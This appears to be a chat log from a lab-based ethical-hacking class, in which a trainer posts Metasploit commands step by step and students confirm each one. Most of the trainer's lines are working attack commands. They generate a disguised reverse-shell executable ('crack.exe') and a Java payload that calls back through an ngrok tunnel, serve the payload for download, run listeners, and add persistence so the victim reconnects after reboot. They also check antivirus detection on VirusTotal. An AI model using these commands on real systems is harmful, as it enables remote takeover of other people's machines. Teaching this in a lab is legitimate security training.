@@ -1,0 +1,79 @@
+00:16:09	sai karthik sastry guggilla:	once repeat the process
+00:20:40	sai karthik sastry guggilla:	k sir
+00:20:46	sai karthik sastry guggilla:	1
+00:23:30	HS Trainer:	sudo ifconfig eth0
+00:28:12	HS Trainer:	sudo msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=kalilinuxip LPORT=2222 -f exe --platform windows -a x64 -o /var/www/html/crack.exe
+00:28:53	sai karthik sastry guggilla:	1
+00:28:53	Dev Shankar:	1
+00:28:59	Mohammed Misbahuddin:	1
+00:30:11	HS Trainer:	sudo msfconsole
+00:31:32	HS Trainer:	use exploit/multi/handler
+00:32:43	HS Trainer:	set payload windows/x64/meterpreter/reverse_tcp
+00:34:05	HS Trainer:	set LHOST kalilinuxip
+00:35:52	HS Trainer:	set LPORT 2222
+00:36:28	HS Trainer:	exploit
+00:37:01	Dev Shankar:	1
+00:37:04	Raghuveer Reddy:	Done
+00:37:06	Prem Aditya Dhulipala:	1
+00:38:22	HS Trainer:	sudo service apache2 start
+00:41:12	HS Trainer:	http://kalilinuxip/file.exe
+00:43:42	sai karthik sastry guggilla:	1
+00:44:13	G Shravan Kumar:	1
+00:46:50	Mohammed Misbahuddin:	im unable to download the file sir
+00:47:42	Javed P:	my windows vm and kali got same ip, so refreshed mac of windows and trying
+00:48:21	Javed P:	and I'm getting 10.  series ip
+00:50:35	Javed P:	ok
+00:51:11	Javed P:	ok sir 1 min
+00:53:05	sai karthik sastry guggilla:	sir pls screen share
+00:53:18	sai karthik sastry guggilla:	you turned off
+00:53:33	sai karthik sastry guggilla:	yes sir
+00:56:10	HS Trainer:	use exploit/windows/local/persistence
+00:58:33	HS Trainer:	set payload windows/meterpreter/reverse_tcp
+00:59:17	HS Trainer:	show options
+01:01:52	HS Trainer:	sessions
+01:04:41	HS Trainer:	set SESSION sessionidnumber
+01:04:49	HS Trainer:	set DELAY 5
+01:07:02	Mohammed Misbahuddin:	1
+01:07:05	sai karthik sastry guggilla:	1
+01:07:07	G Shravan Kumar:	1
+01:08:55	HS Trainer:	use exploit/multi/handler
+01:09:46	HS Trainer:	set payload windows/meterpreter/reverse_tcp
+01:11:32	HS Trainer:	set LHOST kalilinuxipset LPORT 4444
+01:13:53	HS Trainer:	exploit
+01:14:37	sai karthik sastry guggilla:	yes
+01:14:38	Mohammed Misbahuddin:	yes exactly
+01:15:45	sai karthik sastry guggilla:	sir if we run the application again
+01:16:08	sai karthik sastry guggilla:	k
+01:16:50	sai karthik sastry guggilla:	yes sir
+01:17:14	Mohammed Misbahuddin:	show us how to install windows in vm
+01:18:11	Mohammed Misbahuddin:	so that we can restart and do the task if required
+01:18:52	sai karthik sastry guggilla:	sir I download that  windows file but it is not showing in vm ware
+01:30:42	subhani shaik:	Even after reboot also we will get the connection
+01:31:00	subhani shaik:	Got it sir.
+01:31:17	sai karthik sastry guggilla:	that mean user can not catch the file place
+01:31:42	Mohammed Misbahuddin:	so the victim dosnt have to open the file every time to get connection it auto connect if we execute exploit
+01:32:17	sai karthik sastry guggilla:	k sir
+01:34:53	sai karthik sastry guggilla:	yes sir
+01:35:00	subhani shaik:	Sure sir.
+01:35:16	HS Trainer:	break for 10 minutes
+01:35:16	Mohammed Misbahuddin:	yes sir
+01:54:34	HS Trainer:	sudo msfvenom -p java/meterpreter/reverse_tcp LHOST=0.tcp.in.ngrok.io LPORT=12755 --platform java -f jar -o output.jar
+01:55:26	Raghuveer Reddy:	1
+01:55:30	Prem Aditya Dhulipala:	1
+02:02:45	sai karthik sastry guggilla:	1
+02:10:46	HS Trainer:	strings output.jar
+02:13:05	Mohammed Misbahuddin:	1
+02:13:06	sai karthik sastry guggilla:	1
+02:19:17	HS Trainer:	virustotal.com
+02:22:25	sai karthik sastry guggilla:	no
+02:22:29	sai karthik sastry guggilla:	38
+02:22:31	Raghuveer Reddy:	Same for me
+02:22:35	Raghuveer Reddy:	34/66
+02:22:35	Mohammed Misbahuddin:	34
+02:25:40	HS Trainer:	https://www.exploit-db.com/docs/42250'
+02:25:44	HS Trainer:	https://www.exploit-db.com/docs/42250
+02:30:40	sai karthik sastry guggilla:	1
+02:30:40	Raghuveer Reddy:	Yes
+02:39:54	sai karthik sastry guggilla:	sir we have to download all this
+02:40:45	sai karthik sastry guggilla:	k sir
+02:40:56	HS Trainer:	Malware analysis test bed:==============================================1. install guest windows os in virtual machine2. install process monitoring tools like process explorer3. install registry monitoring tools like regshot, regmon4. install network monitoring tools like wireshark , capsa packet analyzer5. install port monitoring tools like currports, tcpview6. install disassembler software like IDA Pro7. install debugger softwares like gdb, windbg, immunity debugger, ollydbg8. install restore creation software like deep freeze
